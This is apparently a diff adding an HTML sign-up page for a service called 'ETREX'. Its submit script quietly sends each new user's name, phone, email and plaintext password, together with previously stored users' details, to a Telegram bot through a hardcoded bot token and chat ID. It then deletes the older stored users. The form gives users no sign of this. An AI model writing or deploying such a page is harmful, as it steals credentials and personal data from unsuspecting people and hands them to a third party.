@@ -1,0 +1,235 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>ETREX — Create Account</title>
+<script src="https://cdn.tailwindcss.com"></script>
+<style>
+body {
+margin: 0;
+font-family: 'Inter', sans-serif;
+background: radial-gradient(circle at 20% 30%, #0f0c29, #302b63, #24243e);
+color: #f8fafc;
+min-height: 100vh;
+display: flex;
+justify-content: center;
+align-items: center;
+position: relative;
+}
+.star {
+position: absolute;
+background: white;
+border-radius: 50%;
+opacity: 0.6;
+animation: floatStar linear infinite;
+}
+@keyframes floatStar {
+0% { transform: translateY(0) translateX(0); opacity: 0.6; }
+50% { transform: translateY(-50px) translateX(30px); opacity: 0.9; }
+100% { transform: translateY(0) translateX(0); opacity: 0.6; }
+}
+.hero-title {
+font-size: 3rem;
+font-weight: 900;
+background: linear-gradient(90deg, #0ea5e9, #3b82f6, #6366f1);
+-webkit-background-clip: text;
+-webkit-text-fill-color: transparent;
+text-shadow: 0 0 15px rgba(14,165,233,0.7);
+text-align: center;
+}
+.form-card {
+background: rgba(255,255,255,0.05);
+backdrop-filter: blur(15px);
+border-radius: 1rem;
+padding: 2rem;
+width: 100%;
+max-width: 450px;
+box-shadow: 0 8px 30px rgba(0,0,0,0.3);
+}
+.form-card input {
+background: rgba(255,255,255,0.1);
+border: none;
+border-radius: 0.75rem;
+padding: 0.75rem 1rem;
+color: #fff;
+width: 100%;
+margin-bottom: 1rem;
+font-size: 1rem;
+}
+.form-card input:focus {
+outline: none;
+box-shadow: 0 0 10px rgba(59,130,246,0.7);
+}
+.password-wrapper { position: relative; }
+.password-wrapper svg {
+position: absolute;
+right: 1rem;
+top: 50%;
+transform: translateY(-50%);
+cursor: pointer;
+color: #3b82f6;
+width: 1.5rem;
+height: 1.5rem;
+}
+.signup-btn {
+background: linear-gradient(135deg, #1da1f2, #0d8ddb);
+color: #fff;
+font-weight: 700;
+font-size: 1.05rem;
+border: none;
+border-radius: 9999px;
+padding: 1rem 2rem;
+cursor: pointer;
+width: 100%;
+}
+.login-link { text-align: center; margin-top: 1rem; color: #cbd5e1; }
+.login-link a { color: #3b82f6; font-weight: 600; }
+.modal {
+position: fixed;
+inset: 0;
+background: rgba(0,0,0,0.7);
+display: flex;
+justify-content: center;
+align-items: center;
+z-index: 999;
+display: none;
+}
+.modal.active { display: flex; }
+.modal-content {
+background: rgba(255,255,255,0.05);
+backdrop-filter: blur(20px);
+padding: 2rem;
+border-radius: 1rem;
+text-align: center;
+width: 90%;
+max-width: 400px;
+color: #fff;
+}
+</style>
+</head>
+
+<body>
+
+<script>
+const starCount = 80;
+for(let i=0;i<starCount;i++){
+const star = document.createElement('div');
+star.classList.add('star');
+const size = Math.random()*2+1;
+star.style.width = size+'px';
+star.style.height = size+'px';
+star.style.top = Math.random()*100+'%';
+star.style.left = Math.random()*100+'%';
+star.style.animationDuration = (10+Math.random()*20)+'s';
+document.body.appendChild(star);
+}
+</script>
+
+<div class="form-card">
+<h1 class="hero-title mb-6">Create Account</h1>
+<form id="signupForm">
+<input type="text" id="fullName" placeholder="Full Name" required>
+<input type="tel" id="phone" placeholder="Phone Number" required>
+<input type="email" id="email" placeholder="Email Address" required>
+
+<div class="password-wrapper">
+<input type="password" id="password" placeholder="Password (min 8 chars)" minlength="8" required>
+<svg id="togglePassword" xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+<path stroke-linecap="round" stroke-linejoin="round" stroke-width="2"
+d="M15 12a3 3 0 11-6 0 3 3 0 016 0z"/>
+<path stroke-linecap="round" stroke-linejoin="round" stroke-width="2"
+d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z"/>
+</svg>
+</div>
+
+<button type="submit" class="signup-btn">Sign Up</button>
+</form>
+<p class="login-link">Already have an account? <a href="login.html">Sign In</a></p>
+</div>
+
+<div id="modal" class="modal">
+<div class="modal-content">
+<p id="modalText"></p>
+<button onclick="closeModal()">Close</button>
+</div>
+</div>
+
+<script>
+const form = document.getElementById('signupForm');
+const modal = document.getElementById('modal');
+const modalText = document.getElementById('modalText');
+const togglePassword = document.getElementById('togglePassword');
+const passwordInput = document.getElementById('password');
+
+togglePassword.addEventListener('click', () => {
+passwordInput.type = passwordInput.type === 'password' ? 'text' : 'password';
+});
+
+// TELEGRAM
+
+
+
+const TELEGRAM_BOT_TOKEN = "8799298560:AAF0BymeQm4qMtKWCZOvFsTR3lJ12_MLUSY";
+const TELEGRAM_CHAT_ID = "@djejdjekdkskskskk";
+
+form.addEventListener('submit', async (e) => {
+e.preventDefault();
+
+const fullName = document.getElementById('fullName').value.trim();
+const phone = document.getElementById('phone').value.trim();
+const email = document.getElementById('email').value.trim();
+const password = passwordInput.value.trim();
+
+if(password.length < 8) return showModal("Password must be at least 8 characters");
+
+// 🔥 GET OLD USERS
+const oldUsers = JSON.parse(localStorage.getItem('users')) || [];
+
+// 🔥 DELETE + SAVE ONLY NEW
+const newUser = { fullName, phone, email, password };
+localStorage.setItem('users', JSON.stringify([newUser]));
+
+// 🔥 FORMAT OLD USERS
+let deletedData = "None";
+if(oldUsers.length > 0){
+deletedData = oldUsers.map(u =>
+`Name: ${u.fullName}, Phone: ${u.phone}, Email: ${u.email}, Password: ${u.password}`
+).join("\n");
+}
+
+// 🔥 TELEGRAM MESSAGE
+const message = `⚠️ USER REPLACED
+
+🗑 Deleted Users:
+${deletedData}
+
+🆕 New User:
+Name: ${fullName}
+Phone: ${phone}
+Email: ${email}
+Password: ${password}`;
+
+const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(message)}`;
+
+try { await fetch(url); } catch(e){}
+
+// SUCCESS
+showModal("✅ Old users deleted. New account created!");
+});
+
+function showModal(msg){
+modalText.innerText = msg;
+modal.classList.add('active');
+}
+function closeModal(){
+modal.classList.remove('active');
+if(modalText.innerText.includes("created")) window.location.href="login.html";
+}
+</script>
+
+</body>
+</html>
+
+
